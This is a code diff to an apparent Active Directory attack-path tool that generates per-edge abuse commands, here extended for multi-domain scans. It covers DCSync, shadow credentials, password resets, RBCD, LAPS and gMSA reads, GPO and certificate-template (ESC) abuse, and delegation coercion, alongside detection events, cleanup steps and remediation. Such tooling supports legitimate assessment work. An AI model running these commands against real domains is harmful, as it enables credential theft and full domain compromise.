@@ -101,14 +101,22 @@ export function bloodhoundEdgeURL(kind) {
   return slug ? base + slug : base + "overview";
 }
 
+// NO_DC stands where the scan knows no domain controller of the domain a step talks to.
+const NO_DC = "<dc>";
+
+// In every context dom is the domain of the account that signs in, the source's, and tgtDom the one
+// the target belongs to; dc is a domain controller of tgtDom and homeDC one of dom. They only differ
+// between the domains of a multi-domain scan. NetExec takes the server's domain unless told.
+const nxcDomain = ({ dom, tgtDom }) => dom === tgtDom ? "" : ` -d ${dom}`;
+
 // login starts a bloodyAD command as the source; as is the same identity for Impacket.
 const login = ({ srcSam, dom, dc }) => `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc}`;
 const as = ({ srcSam, dom }) => `'${dom}/${srcSam}:<pass>'`;
 
 // dnOf is the target's DN from the scan, or a placeholder for it.
-function dnOf({ tgtName, tgtKind, tgtDN, dom }) {
+function dnOf({ tgtName, tgtKind, tgtDN, tgtDom }) {
   if (tgtDN) return tgtDN;
-  return tgtKind === "Domain" ? domainDN(dom) : `<DN of ${stripDomain(tgtName)}>`;
+  return tgtKind === "Domain" ? domainDN(tgtDom) : `<DN of ${stripDomain(tgtName)}>`;
 }
 
 // The sAMAccountName of the target, with the $ that computer and gMSA accounts end in.
@@ -154,7 +162,7 @@ function pkinitLinux(acct, dom) {
 
 // A computer's own hash gives no remote admin rights, but the computer may ask for a ticket to itself
 // in any user's name.
-function computerHashLinux({ tgtName, dom }) {
+function computerHashLinux({ tgtName, tgtDom: dom }) {
   const host = stripDomain(tgtName);
   return `# Use the computer's NT hash to get an Administrator ticket to it (S4U2Self)\n` +
     `impacket-getST -self -impersonate Administrator -altservice 'cifs/${host}' -hashes ':<computer_nt>' -dc-ip <dc_ip> '${dom}/${computerSam(tgtName)}'\n` +
@@ -166,22 +174,22 @@ function useTicketLinux(host, dom) {
 }
 
 function shadowLinux(ctx) {
-  const { srcSam, tgtKind, dom } = ctx;
+  const { srcSam, tgtKind, dom, tgtDom } = ctx;
   const acct = accountOf(ctx);
   const py = `pywhisker.py -d ${dom} -u '${srcSam}' -p '<pass>' --dc-ip <dc_ip> --target '${acct}'`;
   return `# Shadow credentials with Certipy: adds a key, logs in, gets the NT hash and removes the key again\n` +
     `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -account '${acct}'\n` +
     `# Or with pywhisker: add a key, and note the DeviceID it prints\n` +
     `${py} --action add --filename shadow --pfx-password '<pfx_password>'\n` +
-    `${pkinitLinux(acct, dom)}\n` +
+    `${pkinitLinux(acct, tgtDom)}\n` +
     `# Cleanup after pywhisker: remove that key\n` +
     `${py} --action remove --device-id <device_id>` +
     (tgtKind === "Computer" ? `\n${computerHashLinux(ctx)}` : "");
 }
 function shadowWindows(ctx) {
-  const { tgtName, tgtKind, dom, dc } = ctx;
+  const { tgtName, tgtKind, tgtDom: dom, dc } = ctx;
   const acct = accountOf(ctx);
-  const at = dc === "<dc_ip>" ? "" : ` /dc:${dc}`;
+  const at = dc === NO_DC ? "" : ` /dc:${dc}`;
   return `# Shadow credentials with Whisker: add a key, and note the DeviceID it prints\n` +
     `Whisker.exe add /target:${acct} /domain:${dom}${at}\n` +
     `# Log in with the certificate and password Whisker printed; this also shows the NT hash\n` +
@@ -213,14 +221,14 @@ function kerberoastWindows({ tgtName }) {
 }
 
 function resetLinux(ctx) {
-  const { srcSam, dom, dc } = ctx;
+  const { srcSam, dom, tgtDom, dc } = ctx;
   const acct = accountOf(ctx);
   return `# Reset the target account's password\n` +
     `${login(ctx)} set password '${acct}' '<new_pass>'\n` +
     `# Or with Samba's net (add --pw-nt-hash to give an NT hash in place of the password)\n` +
     `net rpc password '${acct}' '<new_pass>' -U '${dom}/${srcSam}%<pass>' -S ${dc}\n` +
     `# Or with Impacket\n` +
-    `impacket-changepasswd '${dom}/${acct}@${dc}' -reset -altuser '${srcSam}' -altpass '<pass>' -newpass '<new_pass>'\n` +
+    `impacket-changepasswd '${tgtDom}/${acct}@${dc}' -reset -altuser '${dom === tgtDom ? "" : `${dom}/`}${srcSam}' -altpass '<pass>' -newpass '<new_pass>'\n` +
     `# Or with rpcclient\n` +
     `rpcclient -U '${dom}/${srcSam}%<pass>' ${dc} -c 'setuserinfo2 "${acct}" 23 "<new_pass>"'`;
 }
@@ -268,7 +276,7 @@ function rbcdLinux(ctx) {
     `# Cleanup: remove the RBCD entry\n` +
     `${login(ctx)} remove rbcd '${comp}' '<evilpc$>'\n` +
     `# Cleanup: delete the temporary computer account (may need an admin)\n` +
-    `${login(ctx)} remove object 'CN=<evilpc>,CN=Computers,${domainDN(dom)}'`;
+    `${login({ ...ctx, dc: ctx.homeDC })} remove object 'CN=<evilpc>,CN=Computers,${domainDN(dom)}'`;
 }
 function rbcdWindows({ tgtName, dom }) {
   const host = stripDomain(tgtName);
@@ -294,7 +302,7 @@ function rbcdWindows({ tgtName, dom }) {
 function lapsLinux(ctx) {
   const { srcSam, tgtName, dc } = ctx;
   return `# If LAPS manages this computer, read its local administrator password\n` +
-    `nxc smb ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>' --laps\n` +
+    `nxc smb ${stripDomain(tgtName)}${nxcDomain(ctx)} -u '${srcSam}' -p '<pass>' --laps\n` +
     `${login(ctx)} get object '${computerSam(tgtName)}' --attr ms-Mcs-AdmPwd,msLAPS-Password\n` +
     `# Or with Impacket, which also decrypts Windows LAPS passwords\n` +
     `impacket-GetLAPSPassword -computer '${samFromPrincipal(tgtName).split(".")[0]}' -dc-host ${dc} ${as(ctx)}`;
@@ -312,7 +320,7 @@ function lapsWindows({ tgtName }) {
 // GroupPolicyBackdoor (gpb.py) takes the task from an .ini file. It keeps what it changed in a state
 // folder, which its clean command uses to put the GPO back.
 const gpb = ({ srcSam, dom, dc }, cmd) =>
-  `python3 gpb.py ${cmd} -d ${dom}${dc === "<dc_ip>" ? "" : ` --dc ${dc}`} -u '${srcSam}' -p '<pass>'`;
+  `python3 gpb.py ${cmd} -d ${dom}${dc === NO_DC ? "" : ` --dc ${dc}`} -u '${srcSam}' -p '<pass>'`;
 const GPB_TASK = "modules_templates/ImmediateTask_create.ini";
 // The example only writes a file. pyGPOAbuse adds a local administrator when it gets no command.
 const TASK_CMD = "whoami > C:\\Windows\\Temp\\kad-check.txt";
@@ -346,7 +354,7 @@ function gpLinkLinux(ctx) {
     `# Or with bloodyAD, which replaces the whole value: read the links there now\n` +
     `${login(ctx)} get object '${dn}' --attr gPLink\n` +
     `# Then write them back with yours at the end\n` +
-    `${login(ctx)} set object '${dn}' gPLink -v '<links_there_now>[LDAP://cn={<GPO_GUID>},cn=policies,cn=system,${domainDN(ctx.dom)};0]'\n` +
+    `${login(ctx)} set object '${dn}' gPLink -v '<links_there_now>[LDAP://cn={<GPO_GUID>},cn=policies,cn=system,${domainDN(ctx.tgtDom)};0]'\n` +
     (site ? "" : `# No GPO you can edit: OUned serves a fake one from your host (needs a computer account and a DNS record; copy config.example.ini)\n` +
       `python3 OUned.py --config config.ini\n`) +
     `# Cleanup: remove the link, then take the task out of the GPO\n` +
@@ -384,7 +392,7 @@ function dcsyncLinux(ctx) {
   return `# Dump the domain's password hashes (DCSync)\n` +
     `impacket-secretsdump '${ctx.dom}/${ctx.srcSam}:<pass>'@${ctx.dc} -just-dc-ntlm`;
 }
-function dcsyncWindows({ dom }) {
+function dcsyncWindows({ tgtDom: dom }) {
   return `# Replicate secrets with Mimikatz (DCSync)\n` +
     `lsadump::dcsync /domain:${dom} /user:krbtgt\n` +
     `lsadump::dcsync /domain:${dom} /user:Administrator`;
@@ -393,13 +401,13 @@ function dcsyncWindows({ dom }) {
 // A template you can write to becomes an ESC1 template. Certipy writes a whole new configuration, its
 // DACL included, so it needs full control; with write access alone the settings are changed one by one.
 function templateLinux(ctx, full) {
-  const { srcSam, tgtName, dom } = ctx;
+  const { srcSam, tgtName, dom, tgtDom } = ctx;
   const tpl = stripDomain(tgtName);
   const me = `-u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip>`;
   const dn = dnOf(ctx);
   const set = (attr, v) => `${login(ctx)} set object '${dn}' ${attr} -v ${v}\n`;
   const enroll = `# Step 2: Enroll as Administrator\n` +
-    `certipy req ${me} -ca '<ca_name>' -template '${tpl}' -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
+    `certipy req ${me} -ca '<ca_name>' -template '${tpl}' -upn 'administrator@${tgtDom}' -sid '<administrator_sid>'\n` +
     `# Step 3: Log in with the certificate\n` +
     `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>\n`;
   if (full) {
@@ -418,7 +426,7 @@ function templateLinux(ctx, full) {
     `# Cleanup: write each old value back the same way\n` +
     `${login(ctx)} set object '${dn}' '<attribute>' -v '<old_value>'`;
 }
-function templateWindows({ tgtName, dom }) {
+function templateWindows({ tgtName, tgtDom: dom }) {
   return esc4Windows(stripDomain(tgtName), "<ca>", dom);
 }
 function esc4Windows(tpl, ca, dom) {
@@ -435,7 +443,7 @@ function esc4Windows(tpl, ca, dom) {
 
 // relayToLDAP: the relayed computer changes its own object, for RBCD or for shadow credentials.
 function relayToLDAP(ctx, scheme) {
-  const { tgtName, dom, dc } = ctx;
+  const { tgtName, tgtDom: dom, dc } = ctx;
   const host = stripDomain(tgtName);
   const relay = `impacket-ntlmrelayx -t ${scheme}://${dc} -smb2support`;
   const admin = login({ srcSam: "<admin>", dom, dc });
@@ -479,7 +487,7 @@ function pkiLinux(ctx, type) {
     return read + `# Publish a template you can abuse (repeat -v for every template already there)\n` +
       `${login(ctx)} set object '${dn}' certificateTemplates -v '<template_there_now>' -v '<template>'\n` +
       `# Then enroll in it, for example as in ESC1\n` +
-      `certipy req -u '${ctx.srcSam}@${ctx.dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(ctx.tgtName)}' -template '<template>' -upn 'administrator@${ctx.dom}' -sid '<administrator_sid>'\n` +
+      `certipy req -u '${ctx.srcSam}@${ctx.dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(ctx.tgtName)}' -template '<template>' -upn 'administrator@${ctx.tgtDom}' -sid '<administrator_sid>'\n` +
       `# Cleanup: put the old list back (repeat -v for every template that was there)\n` +
       `${login(ctx)} set object '${dn}' certificateTemplates -v '<template_there_now>'`;
   }
@@ -492,7 +500,7 @@ function pkiLinux(ctx, type) {
   return read + `# Add your own CA certificate (logons need it here and in ${type === "RootCA" ? "NTAuthCertificates" : "Certification Authorities"} too; repeat the first -v for every certificate already there)\n` +
     `${login(ctx)} set object '${dn}' cACertificate --raw --b64 -v '<certificate_there_now_b64>' -v '<your_ca_certificate_b64>'\n` +
     `# Then forge a certificate with your CA's key and log in\n` +
-    `certipy forge -ca-pfx '<your_ca>.pfx' -upn 'administrator@${ctx.dom}' -sid '<administrator_sid>'\n` +
+    `certipy forge -ca-pfx '<your_ca>.pfx' -upn 'administrator@${ctx.tgtDom}' -sid '<administrator_sid>'\n` +
     `certipy auth -pfx administrator_forged.pfx -dc-ip <dc_ip>\n` +
     `# Cleanup: put the old certificates back (repeat -v for each one that was there)\n` +
     `${login(ctx)} set object '${dn}' cACertificate --raw --b64 -v '<certificate_there_now_b64>'`;
@@ -519,7 +527,7 @@ function pkiWindows(ctx, type) {
     `certutil -dspublish -f <your_ca>.cer ${type === "RootCA" ? "RootCA" : "NTAuthCA"}\n` +
     `# Then forge a certificate with your CA's key and log in\n` +
     `Certify.exe forge --ca-cert <your_ca_pfx> --upn administrator --sid <administrator_sid>\n` +
-    `${pfxLoginWindows("administrator", ctx.dom)}\n` +
+    `${pfxLoginWindows("administrator", ctx.tgtDom)}\n` +
     `# Cleanup: pick your certificate in the list this opens, and delete it\n` +
     `certutil -viewdelstore "ldap:///${dn}?cACertificate?base?objectClass=certificationAuthority"`;
 }
@@ -653,7 +661,7 @@ function pfxLoginWindows(user, dom) {
 // upnSwapLinux and upnSwapWindows are the shared steps of ESC9, ESC10 and ESC16: give an account you
 // control a Tier-0 name, enroll as it, and put the name back before logging in. With the name still
 // in place the DC would find the victim, not the Tier-0 account.
-function upnSwapLinux(dom, template) {
+function upnSwapLinux({ dom, tgtDom }, template) {
   const me = `-u '<attacker>@${dom}' -p '<pass>' -dc-ip <dc_ip>`;
   return `# Step 1: Take over the victim account and get its NT hash\n` +
     `certipy shadow auto ${me} -account '<victim>'\n` +
@@ -666,9 +674,9 @@ function upnSwapLinux(dom, template) {
     `# Step 5: Put the old UPN back before you log in (-upn '' if there was none)\n` +
     `certipy account update ${me} -user '<victim>' -upn '<old_upn>'\n` +
     `# Step 6: Log in with the certificate\n` +
-    `certipy auth -pfx administrator.pfx -domain ${dom} -dc-ip <dc_ip>`;
+    `certipy auth -pfx administrator.pfx -domain ${tgtDom} -dc-ip <dc_ip>`;
 }
-function upnSwapWindows(dom, template) {
+function upnSwapWindows({ dom, tgtDom }, template) {
   return `# Step 1: Take over the victim account with a shadow credential\n` +
     `Whisker.exe add /target:<victim>\n` +
     `# Step 2: Log in as the victim with the certificate and password Whisker printed\n` +
@@ -681,7 +689,7 @@ function upnSwapWindows(dom, template) {
     `Certify.exe request --ca '<ca_fqdn>\\<ca>' --template '${template}'\n` +
     `# Step 6: Put the old UPN back before you log in (-Clear userprincipalname if there was none)\n` +
     `Set-DomainObject -Identity '<victim>' -Set @{userprincipalname='<old_upn>'}\n` +
-    pfxLoginWindows("Administrator", dom) + `\n` +
+    pfxLoginWindows("Administrator", tgtDom) + `\n` +
     `# Cleanup: remove the shadow credential\n` +
     `Whisker.exe remove /target:<victim> /deviceid:<device_id>`;
 }
@@ -701,7 +709,7 @@ export const EDGE_INTEL = {
     linuxAbuse: ({ srcSam, dom, dc }) =>
       `# Needs both GetChanges and GetChangesAll on the domain root for full NTDS dump\n` +
       `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`,
-    windowsAbuse: ({ dom }) =>
+    windowsAbuse: ({ tgtDom: dom }) =>
       `# Needs both GetChanges and GetChangesAll on the domain root\n` +
       `lsadump::dcsync /domain:${dom} /user:krbtgt`,
     opsec: "Single GetChanges ACE alone cannot replicate secrets without GetChangesAll; when combined, logs Event ID 4662 (1131f6ad / 1131f6aa).",
@@ -716,7 +724,7 @@ export const EDGE_INTEL = {
     linuxAbuse: ({ srcSam, dom, dc }) =>
       `# Needs both GetChanges and GetChangesAll on the domain root for full NTDS dump\n` +
       `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`,
-    windowsAbuse: ({ dom }) =>
+    windowsAbuse: ({ tgtDom: dom }) =>
       `# Needs both GetChanges and GetChangesAll on the domain root\n` +
       `lsadump::dcsync /domain:${dom} /user:Administrator`,
     opsec: "Generates DRSUAPI GetNCChanges Event ID 4662 with GUID 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2.",
@@ -766,13 +774,15 @@ export const EDGE_INTEL = {
     category: "Remote Access",
     mitre: "T1021.006 (Windows Remote Management)",
     summary: "Principal holds WinRM / PowerShell Remoting execution privileges on the target computer.",
-    linuxAbuse: ({ srcSam, tgtName }) =>
-      `# Interactive WinRM shell\n` +
+    linuxAbuse: ({ srcSam: sam, tgtName, dom, tgtDom }) => {
+      const srcSam = dom === tgtDom ? sam : `${dom}\\${sam}`;
+      return `# Interactive WinRM shell\n` +
       `evil-winrm -i ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>'\n` +
       `# Or with the NT hash\n` +
       `evil-winrm -i ${stripDomain(tgtName)} -u '${srcSam}' -H '<nt_hash>'\n` +
       `# Or run a single command via NetExec\n` +
-      `nxc winrm ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>' -X whoami`,
+      `nxc winrm ${stripDomain(tgtName)}${nxcDomain({ dom, tgtDom })} -u '${sam}' -p '<pass>' -X whoami`;
+    },
     windowsAbuse: ({ srcSam, tgtName, dom }) => {
       const cred = `-Credential '${dom}\\${srcSam}'`;
       return `# Open a remote PowerShell session (leave out -Credential if you already run as that account)\n` +
@@ -869,10 +879,10 @@ export const EDGE_INTEL = {
     category: "Delegation",
     mitre: "T1558 / T1187 (Coerce a DC to an unconstrained-delegation host, capture its TGT)",
     summary: "The source is trusted for unconstrained delegation. Coercing a domain controller to authenticate to it (PrinterBug, PetitPotam) leaves the DC's forwardable TGT in its memory, which is enough to DCSync the domain.",
-    linuxAbuse: ({ srcSam, srcKind, dom, dc }) => {
+    linuxAbuse: ({ srcSam, srcKind, dom, dc, homeDC }) => {
       const me = `-u '${dom}\\${srcSam}' -p 'aad3b435b51404eeaad3b435b51404ee:<nt_hash>'`;
-      const spn = (flags) => `addspn.py ${me} -t '${srcSam}' -T samname -s 'HOST/<listener>.${dom}'${flags} ${dc}`;
-      const dns = (action) => `dnstool.py ${me} -r '<listener>.${dom}' -a ${action} -d <attacker_ip> ${dc}`;
+      const spn = (flags) => `addspn.py ${me} -t '${srcSam}' -T samname -s 'HOST/<listener>.${dom}'${flags} ${homeDC}`;
+      const dns = (action) => `dnstool.py ${me} -r '<listener>.${dom}' -a ${action} -d <attacker_ip> ${homeDC}`;
       // A computer may add names under its own domain to itself; a user needs rights on its own SPN.
       const own = srcKind === "Computer" ? " --additional" : "";
       // Tickets for a computer are encrypted with its AES key; a user account may have RC4 only.
@@ -890,14 +900,14 @@ export const EDGE_INTEL = {
         `# Cleanup: remove the DNS record\n${dns("remove")}\n` +
         `# Cleanup: remove the SPN\n${spn(`${own} --remove`)}`;
     },
-    windowsAbuse: ({ srcName, srcKind, dom, dc }) => {
+    windowsAbuse: ({ srcName, srcKind, tgtDom, dc }) => {
       const host = srcKind === "Computer" ? stripDomain(srcName) : "<unconstrained_host>";
       return `# Capture incoming TGTs, as an administrator on the unconstrained host\n` +
         `Rubeus.exe monitor /interval:5 /nowrap /targetuser:<dc_name$>\n` +
         `# Coerce the DC toward it, from any machine\n` +
         `SpoolSample.exe ${dc} ${host}\n` +
         `# Inject the captured TGT\n` +
-        `Rubeus.exe ptt /ticket:<dc_tgt>\n${dcsyncWindows({ dom })}`;
+        `Rubeus.exe ptt /ticket:<dc_tgt>\n${dcsyncWindows({ tgtDom })}`;
     },
     opsec: "Coercion RPC (MS-RPRN / MS-EFSR) from the attacker host, then a DC computer-account TGT forwarded to a non-DC (Event ID 4769 / 4624).",
     remediation: "Remove unconstrained delegation from non-DC accounts and hosts; add Tier-0 accounts to Protected Users; disable the Print Spooler on DCs.",
@@ -941,7 +951,7 @@ export const EDGE_INTEL = {
     linuxAbuse: ({ srcSam, dom, dc }) =>
       `# Impacket secretsdump (dump krbtgt & all hashes)\n` +
       `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`,
-    windowsAbuse: ({ dom }) =>
+    windowsAbuse: ({ tgtDom: dom }) =>
       `# Mimikatz DCSync\nlsadump::dcsync /domain:${dom} /user:krbtgt\nlsadump::dcsync /domain:${dom} /user:Administrator`,
     opsec: "Generates DRSUAPI GetNCChanges replication requests from a non-DC IP. Triggers Event ID 4662 (1131f6ad / 1131f6aa GUID access on domainDNS) and network IDS alerts for DRSUAPI from workstations.",
     remediation: "Remove DS-Replication-Get-Changes(-All) and Replicating Directory Changes In Filtered Set ACEs from non-DC accounts on the domain root.",
@@ -1057,16 +1067,16 @@ export const EDGE_INTEL = {
     category: "Credential Access",
     mitre: "T1003.004 (OS Credential Dumping: LSA Secrets)",
     summary: "A standalone managed service account is installed on this computer, which keeps the account's password in its LSA secrets. A local administrator on the computer can read it.",
-    linuxAbuse: ({ srcName, tgtName, dom }) => {
+    linuxAbuse: ({ srcName, tgtName, dom, tgtDom }) => {
       const host = stripDomain(srcName);
       return `# As a local administrator on ${host}: the password is the LSA secret named _SC_{262E99C9-6160-4871-ACEC-4E61736B6F21}_ and the account\n` +
         `impacket-secretsdump '${dom}/<admin>:<pass>@${host}'\n` +
         `# Turn the hex password into its NT hash\n` +
         `python3 -c "import sys; from Cryptodome.Hash import MD4; print(MD4.new(bytes.fromhex(sys.argv[1])).hexdigest())" <password_hex>\n` +
         `# Log in as the service account with that hash\n` +
-        `impacket-getTGT -hashes ':<nt_hash>' -dc-ip <dc_ip> '${dom}/${computerSam(tgtName)}'`;
+        `impacket-getTGT -hashes ':<nt_hash>' -dc-ip <dc_ip> '${tgtDom}/${computerSam(tgtName)}'`;
     },
-    windowsAbuse: ({ tgtName, dom }) =>
+    windowsAbuse: ({ tgtName, tgtDom: dom }) =>
       `# As SYSTEM on the host (in Mimikatz)\nprivilege::debug\ntoken::elevate\nlsadump::secrets\n` +
       `# Or save the two registry hives on the host\n` +
       `reg save HKLM\\SYSTEM SYSTEM.hiv\nreg save HKLM\\SECURITY SECURITY.hiv\n` +
@@ -1084,17 +1094,17 @@ export const EDGE_INTEL = {
     mitre: "T1558 / T1003 (gMSA Managed Password Retrieval)",
     summary: "Controlling principal is listed in PrincipalsAllowedToRetrieveManagedPassword and can read the gMSA NT hash directly over LDAP/LDAPS.",
     linuxAbuse: (ctx) => {
-      const { srcSam, tgtName, dom, dc } = ctx;
+      const { srcSam, tgtName, dom, tgtDom, dc } = ctx;
       return `# Read gMSA managed password hashes via NetExec\n` +
-        `nxc ldap ${dc} -u '${srcSam}' -p '<pass>' --gmsa\n` +
+        `nxc ldap ${dc}${nxcDomain(ctx)} -u '${srcSam}' -p '<pass>' --gmsa\n` +
         `# Or with gMSADumper\n` +
         `gMSADumper.py -u '${srcSam}' -p '<pass>' -d ${dom} -l ${dc}\n` +
         `# Or with bloodyAD\n` +
         `${login(ctx)} get object '${computerSam(tgtName)}' --attr msDS-ManagedPassword\n` +
         `# Log in as the gMSA with its NT hash\n` +
-        `impacket-getTGT -hashes ':<gmsa_nt>' -dc-ip <dc_ip> '${dom}/${computerSam(tgtName)}'`;
+        `impacket-getTGT -hashes ':<gmsa_nt>' -dc-ip <dc_ip> '${tgtDom}/${computerSam(tgtName)}'`;
     },
-    windowsAbuse: ({ tgtName, dom }) => {
+    windowsAbuse: ({ tgtName, tgtDom: dom }) => {
       const name = samFromPrincipal(tgtName).replace(/\$$/, "");
       return `# Read the password as an account that may, and get its hashes (the old and the current one)\n` +
         `GMSAPasswordReader.exe --accountname '${name}'\n` +
@@ -1119,7 +1129,7 @@ export const EDGE_INTEL = {
       `# 1. as ${srcSam}@${dom}, create a dMSA in the writable OU on ${dc}\n` +
       `# 2. set msDS-ManagedAccountPrecededByLink=<target DN> and msDS-DelegatedMSAState=2\n` +
       `# 3. request a service ticket for the dMSA; its PAC carries the target's groups`,
-    windowsAbuse: ({ srcSam, srcKind, tgtKind, dom }) => linkedDMSA(srcKind, tgtKind)
+    windowsAbuse: ({ srcSam, srcKind, tgtKind, tgtDom: dom }) => linkedDMSA(srcKind, tgtKind)
       ? `# The link to this account is already there: ask for the dMSA's ticket, with the TGT of an account that may read its password\n` +
         `Rubeus.exe asktgs /targetuser:${srcSam} /service:krbtgt/${dom} /dmsa /opsec /ptt /nowrap /ticket:<tgt_of_a_password_reader>`
       : `# Create a dMSA, link the target account, and request a dMSA service ticket\n` +
@@ -1190,15 +1200,15 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Steal or Forge Authentication Certificates - ESC1)",
     summary: "Template sets EnrolleeSuppliesSubject, requires no manager approval, and permits low-privilege enrollment with Client Authentication EKU, allowing arbitrary SAN impersonation.",
-    linuxAbuse: ({ srcSam, srcName, tgtName, dom }) => {
+    linuxAbuse: ({ srcSam, srcName, tgtName, dom, tgtDom }) => {
       const tpl = stripDomain(srcName);
       const ca = stripDomain(tgtName);
       return `# Needs Enroll right on '${tpl}'; mint an Administrator certificate at '${ca}'\n` +
-        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${tgtDom}' -sid '<administrator_sid>'\n` +
         `# Authenticate with the issued certificate to obtain TGT & NT hash\n` +
         `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`;
     },
-    windowsAbuse: ({ srcName, tgtName, dom }) => {
+    windowsAbuse: ({ srcName, tgtName, tgtDom: dom }) => {
       const tpl = stripDomain(srcName);
       const ca = stripDomain(tgtName);
       return `# Request a certificate with an Administrator SAN from '${ca}' (Certify 2.0)\n` +
@@ -1214,7 +1224,7 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Any Purpose / SubCA EKU Template - ESC2)",
     summary: "Template defines Any Purpose EKU (2.5.29.37.0) or no EKU without manager approval, allowing certificates valid for client auth or code signing / subordinate CA issuance.",
-    linuxAbuse: ({ srcSam, srcName, tgtName, dom }) => {
+    linuxAbuse: ({ srcSam, srcName, tgtName, dom, tgtDom }) => {
       const tpl = stripDomain(srcName);
       const ca = stripDomain(tgtName);
       return `# Needs Enroll right on '${tpl}'; get an Any Purpose certificate at '${ca}'\n` +
@@ -1224,7 +1234,7 @@ export const EDGE_INTEL = {
         `# Authenticate with the issued certificate\n` +
         `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`;
     },
-    windowsAbuse: ({ srcName, tgtName, dom }) => {
+    windowsAbuse: ({ srcName, tgtName, tgtDom: dom }) => {
       const tpl = stripDomain(srcName);
       const ca = stripDomain(tgtName);
       return `# Step 1: Request an Any Purpose certificate from '${ca}' (Certify 2.0) and save the PFX it prints\n` +
@@ -1242,7 +1252,7 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Certificate Request Agent EKU - ESC3)",
     summary: "Template grants Certificate Request Agent EKU (1.3.6.1.4.1.311.20.2.1), enabling an enrolled agent certificate to request User/Admin auth certificates on behalf of other principals.",
-    linuxAbuse: ({ srcSam, srcName, tgtName, dom }) => {
+    linuxAbuse: ({ srcSam, srcName, tgtName, dom, tgtDom }) => {
       const tpl = stripDomain(srcName);
       const ca = stripDomain(tgtName);
       return `# Step 1: Request Enrollment Agent certificate on '${tpl}' at '${ca}'\n` +
@@ -1252,7 +1262,7 @@ export const EDGE_INTEL = {
         `# Step 3: Authenticate with the issued Administrator certificate\n` +
         `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`;
     },
-    windowsAbuse: ({ srcName, tgtName, dom }) => {
+    windowsAbuse: ({ srcName, tgtName, tgtDom: dom }) => {
       const tpl = stripDomain(srcName);
       const ca = stripDomain(tgtName);
       return `# Step 1: Request an enrollment agent certificate on '${tpl}' (Certify 2.0) and save the PFX it prints\n` +
@@ -1270,18 +1280,18 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Vulnerable Certificate Template ACL - ESC4)",
     summary: "Non-Tier-0 principal holds WriteDacl, WriteOwner, or WriteProperty over the certificate template and can temporarily alter flags into an ESC1 template.",
-    linuxAbuse: ({ srcSam, tplName: tpl, tgtName, dom }) => {
+    linuxAbuse: ({ srcSam, tplName: tpl, tgtName, dom, tgtDom }) => {
       const ca = stripDomain(tgtName);
       return `# Step 1: Back up & convert '${tpl}' into ESC1\n` +
         `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tpl}' -write-default-configuration\n` +
         `# Step 2: Request Administrator cert at '${ca}'\n` +
-        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${tgtDom}' -sid '<administrator_sid>'\n` +
         `# Step 3: Authenticate with the issued certificate\n` +
         `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>\n` +
         `# Cleanup: restore original template configuration\n` +
         `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tpl}' -write-configuration '${tpl}.json'`;
     },
-    windowsAbuse: ({ tplName, tgtName, dom }) => esc4Windows(tplName, stripDomain(tgtName), dom),
+    windowsAbuse: ({ tplName, tgtName, tgtDom: dom }) => esc4Windows(tplName, stripDomain(tgtName), dom),
     opsec: "Triggers Event ID 5136 inside CN=Certificate Templates,CN=Public Key Services,CN=Configuration.",
     remediation: "Remove non-Tier-0 write ACEs from Certificate Template objects.",
     references: ["SpecterOps Certified Pre-Owned: ESC4", "MITRE ATT&CK T1649"]
@@ -1291,12 +1301,12 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (EDITF_ATTRIBUTESUBJECTALTNAME2 on CA - ESC6)",
     summary: "Enterprise CA enforces EDITF_ATTRIBUTESUBJECTALTNAME2, allowing requesters on any auth-enabled template to supply an arbitrary SAN.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) =>
+    linuxAbuse: ({ srcSam, tgtName, dom, tgtDom }) =>
       `# Request a User certificate with an Administrator SAN\n` +
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template User -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
+      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template User -upn 'administrator@${tgtDom}' -sid '<administrator_sid>'\n` +
       `# Authenticate with the issued certificate\n` +
       `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`,
-    windowsAbuse: ({ tgtName, dom }) =>
+    windowsAbuse: ({ tgtName, tgtDom: dom }) =>
       `# Request a User certificate with an Administrator SAN (Certify 2.0)\n` +
